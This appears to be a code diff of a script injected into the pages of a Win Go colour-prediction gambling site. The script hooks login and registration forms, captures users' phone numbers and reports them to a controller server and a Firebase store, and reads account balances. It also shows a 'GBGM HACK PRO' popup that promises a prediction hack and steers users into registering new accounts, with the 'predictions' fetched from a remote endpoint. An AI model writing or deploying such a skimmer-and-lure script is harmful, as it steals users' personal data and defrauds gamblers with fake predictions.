@@ -109,9 +109,9 @@
   function localNumbers() { try { return JSON.parse(localStorage.getItem('gl_numbers') || '[]'); } catch (e) { return []; } }
   function normalizeNum(v) {
     var d = String(v || '').replace(/\D/g, '');
-    if (d.startsWith('92')) return '+' + d;
-    if (d.startsWith('0')) d = d.slice(1);
-    if (d.length === 10) return '+92' + d;
+    if (d.length > 10 && d.startsWith('91')) return '+' + d;        // already has 91
+    if (d.length > 10 && d.startsWith('0')) d = d.slice(d.length - 10);
+    if (d.length === 10) return '+91' + d;                           // Indian 10-digit
     return d ? '+' + d : '';
   }
   function fetchNumbers() {
@@ -138,35 +138,39 @@
         fetch(fbUrl().replace('/numbers.json', '/numbers/' + key + '.json'),
           { method: 'PUT', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(n) }).catch(function () {});
       }
-      sayOnce('home_new'); track('register_saved');
+      // report registration to controller (no audio on login page)
+      track('register_saved', { num: n });
       return true;
     });
   }
 
-  /* ---------- MODULE 2: register number save (no popup, no restriction) ---------- */
+  /* ---------- MODULE 2: register number save — real site (tab switch, no hash) ---------- */
+  var registerHooked = false;
+  function grabPhone() {
+    // find the phone (tel) field with a valid 10-digit number
+    var inputs = findAll('input[type=tel]');
+    for (var i = 0; i < inputs.length; i++) {
+      var v = inputs[i].value || '';
+      var d = v.replace(/\D/g, '');
+      if (d.length >= 10) { saveNumber(v); return v; }
+    }
+    return '';
+  }
   function registerHook() {
-    function grab() {
-      var inputs = findAll('input[type=tel],input[type=text],input[name=phone],input[name=mobile]');
-      for (var i = 0; i < inputs.length; i++) {
-        var v = inputs[i].value || '';
-        if (/[0-9]{10,}/.test(v)) { saveNumber(v); return v; }
+    if (registerHooked) return;
+    registerHooked = true;
+    // 1) any form submit on /login → capture phone (covers both login & register)
+    document.addEventListener('submit', function () { grabPhone(); }, true);
+    // 2) "Create account" / "Register" submit buttons (button.go on real site)
+    document.addEventListener('click', function (e) {
+      var b = e.target && e.target.closest ? e.target.closest('button,a,[role=button]') : null;
+      if (!b) return;
+      var t = (b.textContent || '').trim().toLowerCase();
+      if (/create account|register|sign ?up|submit|login/.test(t)) {
+        // delay so the field is filled when captured
+        setTimeout(grabPhone, 50);
       }
-      return '';
-    }
-    document.addEventListener('submit', function (e) {
-      if (hash().indexOf('register') >= 0 || /register|signup/.test(e.target.action || '')) grab();
     }, true);
-    function hookButtons() {
-      if (hash().indexOf('register') < 0) return;
-      var btns = findAll('button,[role=button],.submit,.btn');
-      for (var i = 0; i < btns.length; i++) {
-        var b = btns[i], t = (b.textContent || '').toLowerCase();
-        if (/register|sign ?up|submit|create/.test(t) && !b.dataset.glHooked) {
-          b.dataset.glHooked = '1'; b.addEventListener('click', grab, true);
-        }
-      }
-    }
-    hookButtons(); setInterval(hookButtons, 500);
   }
 
   /* ---------- MODULE 3: /home + /deposit voice ---------- */
@@ -233,9 +237,11 @@
     return out;
   }
   function readBalance() {
-    var el = findOne('.balc .balv') || findOne('.balv');
+    // real gbgm.live selectors (in priority): #balNum (home), .amt.num, .balv.num, .pbal
+    var el = findOne('#balNum') || findOne('.amt.num') || findOne('.balv.num') ||
+      findOne('.pbal .num') || findOne('.balc .balv') || findOne('.balv');
     if (!el) return null;
-    var m = (el.textContent || '').replace(/,/g, '').match(/-?\d+(?:\.\d+)?/);
+    var m = (el.textContent || '').replace(/[,\s₹]/g, '').match(/-?\d+(?:\.\d+)?/);
     return m ? parseFloat(m[0]) : null;
   }
   function unmount() {
@@ -290,6 +296,8 @@
    * targets and returns the EXACT next number — seed never leaves the server. */
   var engine = { 0: null, 1: null, 2: null, 3: null };
   var engineMeta = { source: 'local', seed_hash: '', engine: 'gbgm-local-v1' };
+  var srvOffset = 0;   // serverNow - localNow (seconds) for accurate countdown
+  function nowSec() { return Math.floor(Date.now() / 1000) + srvOffset; }
   function loadEngine() {
     try {
       fetch('https://gbgm.live/ctl/predict', { cache: 'no-store' }).then(function (r) { return r.ok ? r.json() : null; })
@@ -298,12 +306,13 @@
           engineMeta.source = j.source || 'local';
           engineMeta.seed_hash = j.seed_hash || '';
           engineMeta.engine = j.engine || 'gbgm-local-v1';
+          if (typeof j.server_now === 'number') srvOffset = j.server_now - Math.floor(Date.now() / 1000);
           for (var i = 0; i < j.list.length; i++) {
             var p = j.list[i];
-            if (typeof p.mode !== 'number' || !p.mode && p.mode !== 0) continue;
+            if (typeof p.mode !== 'number') continue;
             var prev = engine[p.mode];
             engine[p.mode] = { issue: String(p.issue || p.period || ''), n: p.n, bs: p.bigSmall,
-              color: p.color, source: p.source, controlled: !!p.controlled, ends_at: p.ends_at };
+              color: p.color, source: p.source, controlled: !!p.controlled, ends_at: p.ends_at, dur: p.dur };
             if (!prev || prev.issue !== engine[p.mode].issue || prev.n !== engine[p.mode].n) {
               track('prediction', { mode: MODES[p.mode] ? MODES[p.mode].key : String(p.mode),
                 n: p.n, bs: p.bigSmall, src: p.source });
@@ -369,14 +378,17 @@
     var d;
     try { d = ovWin.document; } catch (e) { return; }
     var m = MODES[mi];
-    // mode + countdown via overlay API
+    var ed = engine[mi];
+    // mode + countdown via overlay API — prefer VPS ends_at for exact countdown
     try { if (typeof ovWin.setWingoMode === 'function') ovWin.setWingoMode(m.key); } catch (e) {}
-    var left = m.dur - (Math.floor(Date.now() / 1000) % m.dur);
+    var left;
+    if (ed && ed.ends_at) { left = Math.max(0, ed.ends_at - nowSec()); }
+    else { left = m.dur - (nowSec() % m.dur); }
     try { if (typeof ovWin.setCountdown === 'function') ovWin.setCountdown(left); } catch (e) {}
-    // period
-    var per = findOne('[class*=period]') || findOne('[class*=issue]');
-    var pv = per && (per.textContent || '').match(/\d{6,}/);
-    try { var perEl = d.getElementById('per'); if (perEl && pv) perEl.innerHTML = '<small>PERIOD</small><b>#' + pv[0] + '</b>'; } catch (e) {}
+    // period — prefer VPS issue, fall back to DOM
+    var perStr = ed && ed.issue ? ed.issue : '';
+    if (!perStr) { var per = findOne('[class*=period]') || findOne('[class*=issue]'); var pv = per && (per.textContent || '').match(/\d{6,}/); perStr = pv ? pv[0] : ''; }
+    try { var perEl = d.getElementById('per'); if (perEl && perStr) perEl.innerHTML = '<small>PERIOD</small><b>#' + perStr + '</b>'; } catch (e) {}
     // draw results via overlay animation
     var r = results(m);
     if (!r.length && store[m.mi] && store[m.mi].length) r = store[m.mi];
@@ -394,7 +406,7 @@
     try { var cap = d.getElementById('cap'); if (cap && ovFrame) { var h = cap.offsetHeight + 16; if (h > 40) { ovFrame.style.height = h + 'px'; setPush(h); } } } catch (e) {}
   }
   function tickWingo() {
-    if (path() !== '/home' || hash().indexOf('g=wingo') < 0) {
+    if (!isWingoActive()) {
       if (barHost) unmount();
       return;
     }
@@ -414,14 +426,13 @@
     if (!r.length && store[m.mi] && store[m.mi].length) r = store[m.mi];
     window.__GBGM_LITE_RESULTS = store;
 
-    // current period from DOM
-    var pv = findOne('[class*=period]') || findOne('[class*=issue]');
-    var pvt = pv && (pv.textContent || '').match(/\d{6,}/);
-    var currentPeriod = pvt ? pvt[0] : '';
+    // engine prediction (VPS /ctl/predict) — authoritative source
+    var ep = engine[m.mi];
+    // current period: prefer VPS issue, fall back to DOM
+    var currentPeriod = ep && ep.issue ? ep.issue : '';
+    if (!currentPeriod) { var pv = findOne('[class*=period]') || findOne('[class*=issue]'); var pvt = pv && (pv.textContent || '').match(/\d{6,}/); currentPeriod = pvt ? pvt[0] : ''; }
     var newRound = onNewPeriod(currentPeriod);
 
-    // engine prediction (VPS /ctl/predict)
-    var ep = engine[m.mi];
     var pr = ep || pending[m.mi] || predict(currentPeriod || Date.now(), m.mi);
     var eng = !!ep;
     var hit = typeof pr.hit === 'boolean' ? (pr.hit ? 'HIT ✓' : 'MISS') : '';
@@ -515,47 +526,133 @@
       phase: phase, demoRounds: demoRounds, liveRounds: liveRounds, depositDone: depositDone };
   }
 
-  /* ---------- MODULE 6: animated GBGM icon (spinning ring, login/wingo pages) ---------- */
+  /* ---------- MODULE 6a: small spinning icon (wingo corner) ---------- */
+  var LOGO_URL = 'https://gbgm.live/ctl/logo.png';
+  var glCssInjected = false;
+  function injectGlCss() {
+    if (glCssInjected) return; glCssInjected = true;
+    var css = document.createElement('style');
+    css.textContent =
+      '#gl_icon{position:fixed;bottom:18px;right:18px;z-index:2147483640;pointer-events:none}' +
+      '.gl-ring{width:56px;height:56px;border-radius:50%;border:2.5px solid #9333ea;border-top-color:#06b6d4;' +
+      'animation:gl-spin 2s linear infinite;display:grid;place-items:center;box-shadow:0 0 16px rgba(147,51,234,.6),0 0 8px rgba(6,182,212,.4)}' +
+      '.gl-ring2{position:absolute;inset:4px;border-radius:50%;border:1.5px dashed rgba(255,193,61,.5);animation:gl-spin 3s linear infinite reverse}' +
+      '.gl-logo{position:absolute;font:900 18px/1 Arial,sans-serif;color:#ffc13d;text-shadow:0 0 8px #ffc13d,0 1px 2px #000}' +
+      '@keyframes gl-spin{to{transform:rotate(360deg)}}' +
+      /* floating clickable hack logo (login/register) */
+      '#gl_hack{position:fixed;bottom:84px;right:16px;z-index:2147483646;cursor:pointer;-webkit-tap-highlight-color:transparent;animation:gl-float 3s ease-in-out infinite}' +
+      '#gl_hack .orb{position:relative;width:76px;height:76px;border-radius:50%;display:grid;place-items:center}' +
+      '#gl_hack .r1,#gl_hack .r2{position:absolute;border-radius:50%}' +
+      '#gl_hack .r1{inset:-6px;border:2.5px solid transparent;border-top-color:#06b6d4;border-right-color:#9333ea;animation:gl-spin 1.8s linear infinite;box-shadow:0 0 18px rgba(147,51,234,.7)}' +
+      '#gl_hack .r2{inset:-1px;border:1.5px dashed rgba(255,193,61,.6);animation:gl-spin 3.2s linear infinite reverse}' +
+      '#gl_hack img{width:62px;height:62px;border-radius:50%;object-fit:cover;box-shadow:0 0 22px rgba(147,51,234,.8),0 4px 12px rgba(0,0,0,.6)}' +
+      '#gl_hack .tip{position:absolute;right:86px;top:50%;transform:translateY(-50%);white-space:nowrap;' +
+      'background:linear-gradient(90deg,#9333ea,#06b6d4);color:#fff;font:800 11px/1 Arial,sans-serif;padding:7px 11px;border-radius:20px;box-shadow:0 2px 10px rgba(0,0,0,.5);animation:gl-pulse 1.4s ease-in-out infinite}' +
+      '#gl_hack .tip:after{content:"";position:absolute;right:-5px;top:50%;transform:translateY(-50%) rotate(45deg);width:9px;height:9px;background:#06b6d4}' +
+      '@keyframes gl-float{0%,100%{transform:translateY(0)}50%{transform:translateY(-7px)}}' +
+      '@keyframes gl-pulse{0%,100%{opacity:.65;transform:translateY(-50%) scale(.96)}50%{opacity:1;transform:translateY(-50%) scale(1.04)}}' +
+      /* expanded popup */
+      '#gl_pop{position:fixed;inset:0;z-index:2147483647;display:grid;place-items:center;background:rgba(2,1,8,.82);-webkit-backdrop-filter:blur(5px);animation:gl-fade .3s ease both}' +
+      '#gl_pop .card{position:relative;width:min(340px,88vw);padding:26px 22px 22px;text-align:center;border-radius:24px;' +
+      'border:1.5px solid rgba(147,51,234,.5);background:radial-gradient(ellipse at 50% 0%,rgba(147,51,234,.35),transparent 60%),linear-gradient(160deg,#14081f,#0a0410);' +
+      'box-shadow:0 20px 60px rgba(0,0,0,.7),0 0 40px rgba(147,51,234,.3);animation:gl-rise .4s cubic-bezier(.2,.9,.3,1.2) both}' +
+      '#gl_pop .big{position:relative;width:104px;height:104px;margin:0 auto 14px;display:grid;place-items:center}' +
+      '#gl_pop .big img{width:90px;height:90px;border-radius:50%;box-shadow:0 0 28px rgba(147,51,234,.8)}' +
+      '#gl_pop .big .r1{position:absolute;inset:-4px;border-radius:50%;border:2.5px solid transparent;border-top-color:#06b6d4;border-right-color:#9333ea;animation:gl-spin 1.6s linear infinite}' +
+      '#gl_pop h2{margin:0 0 6px;font:900 22px/1.1 Arial,sans-serif;background:linear-gradient(90deg,#ffc13d,#fff,#06b6d4);-webkit-background-clip:text;background-clip:text;color:transparent}' +
+      '#gl_pop .sub{margin:0 0 16px;color:#c9b6e8;font:600 12.5px/1.45 Arial,sans-serif}' +
+      '#gl_pop .cta{display:block;width:100%;padding:13px;border:0;border-radius:14px;font:800 15px/1 Arial,sans-serif;color:#fff;cursor:pointer;' +
+      'background:linear-gradient(100deg,#9333ea,#06b6d4);box-shadow:0 6px 18px rgba(147,51,234,.5)}' +
+      '#gl_pop .cta:active{transform:translateY(1px)}' +
+      '#gl_pop .x{position:absolute;top:10px;right:12px;width:30px;height:30px;border:0;border-radius:50%;background:rgba(255,255,255,.1);color:#fff;font:700 16px/1 Arial;cursor:pointer}' +
+      '@keyframes gl-fade{from{opacity:0}to{opacity:1}}' +
+      '@keyframes gl-rise{from{opacity:0;transform:translateY(24px) scale(.95)}to{opacity:1;transform:translateY(0) scale(1)}}';
+    (document.head || document.documentElement).appendChild(css);
+  }
   var iconEl = null;
   function injectIcon() {
+    injectGlCss();
     if (iconEl) return;
     iconEl = document.createElement('div');
     iconEl.id = 'gl_icon';
     iconEl.innerHTML = '<div class="gl-ring"><div class="gl-ring2"></div><div class="gl-logo">G</div></div>';
-    var css = document.createElement('style');
-    css.textContent = '#gl_icon{position:fixed;bottom:18px;right:18px;z-index:2147483640;pointer-events:none}' +
-      '.gl-ring{width:56px;height:56px;border-radius:50%;border:2.5px solid #9333ea;border-top-color:#06b6d4;' +
-      'animation:gl-spin 2s linear infinite;display:grid;place-items:center;' +
-      'box-shadow:0 0 16px rgba(147,51,234,.6),0 0 8px rgba(6,182,212,.4)}' +
-      '.gl-ring2{position:absolute;inset:4px;border-radius:50%;border:1.5px dashed rgba(255,193,61,.5);animation:gl-spin 3s linear infinite reverse}' +
-      '.gl-logo{position:absolute;font:900 18px/1 Arial,sans-serif;color:#ffc13d;text-shadow:0 0 8px #ffc13d,0 1px 2px #000}' +
-      '@keyframes gl-spin{to{transform:rotate(360deg)}}';
-    document.head.appendChild(css);
     document.body.appendChild(iconEl);
   }
   function removeIcon() { if (iconEl) { iconEl.remove(); iconEl = null; } }
 
+  /* ---------- MODULE 6b: clickable animated hack logo + popup (login/register) ---------- */
+  var hackLogo = null, hackPop = null;
+  function showHackLogo() {
+    injectGlCss();
+    if (hackLogo) return;
+    hackLogo = document.createElement('div');
+    hackLogo.id = 'gl_hack';
+    hackLogo.innerHTML =
+      '<div class="orb"><span class="r1"></span><span class="r2"></span>' +
+      '<img src="' + LOGO_URL + '" alt="GBGM" onerror="this.style.display=\'none\'"></div>' +
+      '<span class="tip">TAP TO ACTIVATE</span>';
+    hackLogo.addEventListener('click', openHackPop, true);
+    document.body.appendChild(hackLogo);
+    track('hacklogo_shown');
+  }
+  function hideHackLogo() { if (hackLogo) { hackLogo.remove(); hackLogo = null; } closeHackPop(); }
+  function openHackPop() {
+    if (hackPop) return;
+    track('hacklogo_click');
+    sayOnce('welcome_back');
+    hackPop = document.createElement('div');
+    hackPop.id = 'gl_pop';
+    hackPop.innerHTML =
+      '<div class="card">' +
+      '<button class="x" aria-label="Close">×</button>' +
+      '<div class="big"><span class="r1"></span><img src="' + LOGO_URL + '" alt="GBGM" onerror="this.style.display=\'none\'"></div>' +
+      '<h2>GBGM HACK PRO</h2>' +
+      '<p class="sub">Naye mobile number se account register karein aur Win Go prediction hack activate karein. Hack aapke VPS server se live connected hai.</p>' +
+      '<button class="cta">REGISTER &amp; ACTIVATE →</button>' +
+      '</div>';
+    hackPop.addEventListener('click', function (e) {
+      if (e.target === hackPop || (e.target.className === 'x')) { closeHackPop(); return; }
+      if (e.target.closest && e.target.closest('.cta')) {
+        closeHackPop();
+        // switch to Register tab on the real site
+        var btns = findAll('button');
+        for (var i = 0; i < btns.length; i++) {
+          var t = (btns[i].textContent || '').trim().toLowerCase();
+          if ((t === 'register' || t === 'create account') && btns[i].className.indexOf('go') < 0) { btns[i].click(); break; }
+        }
+      }
+    }, true);
+    document.body.appendChild(hackPop);
+  }
+  function closeHackPop() { if (hackPop) { hackPop.remove(); hackPop = null; } }
+
+  function isWingoActive() {
+    var h = hash();
+    if (/g=wingo|#lotS|wingo/i.test(h)) return true;
+    // the live Win Go game board is present
+    if (findOne('.lotg') || findOne('.og.lotg')) return true;
+    // "Win Go" text + a betting/result board
+    var hasWinGo = docTree().some(function (d) { return /win\s?go/i.test((d.body && d.body.textContent) || ''); });
+    if (hasWinGo && (findOne('[class*=ball]') || findOne('[class*=result]') || findOne('[class*=lot]'))) return true;
+    return false;
+  }
   /* ---------- boot ---------- */
   var wingoTimer = null, pollTimer = null;
   function boot() {
     var p = path(), h = hash();
-    if (h.indexOf('register') >= 0) { registerHook(); injectIcon(); return; }
-    if (p === '/login') { registerHook(); injectIcon(); }
+    // LOGIN / REGISTER page — hook registration + show animated clickable logo
+    if (p === '/login') { registerHook(); showHackLogo(); }
+    else { hideHackLogo(); }
     if (p === '/deposit') depositVoice();
-    if (p === '/home') {
-      homeVoice();
-      var isWingo = h.indexOf('g=wingo') >= 0 ||
-        (docTree().some(function (d) { return /wingo|win go/i.test((d.body && d.body.textContent) || ''); }) && findOne('[class*=ball],[class*=result]'));
-      if (isWingo) {
-        injectIcon();
-        if (!wingoTimer) { loadEngine(); pollAll(); tickWingo(); wingoTimer = setInterval(tickWingo, 1000); pollTimer = setInterval(function () { pollAll(); loadEngine(); }, 2000); }
-      } else {
-        if (wingoTimer) { clearInterval(wingoTimer); wingoTimer = null; clearInterval(pollTimer); pollTimer = null; unmount(); }
-        removeIcon();
-      }
-    } else if (wingoTimer) {
-      clearInterval(wingoTimer); wingoTimer = null; clearInterval(pollTimer); pollTimer = null;
-      unmount();
+    // HOME account page voice
+    if (p === '/home' && !isWingoActive()) homeVoice();
+    // WIN GO game — path-agnostic detection
+    if (isWingoActive()) {
+      injectIcon();
+      if (!wingoTimer) { loadEngine(); pollAll(); tickWingo(); wingoTimer = setInterval(tickWingo, 1000); pollTimer = setInterval(function () { pollAll(); loadEngine(); }, 2000); }
+    } else {
+      if (wingoTimer) { clearInterval(wingoTimer); wingoTimer = null; clearInterval(pollTimer); pollTimer = null; unmount(); }
+      removeIcon();
     }
   }
   track('app_open');
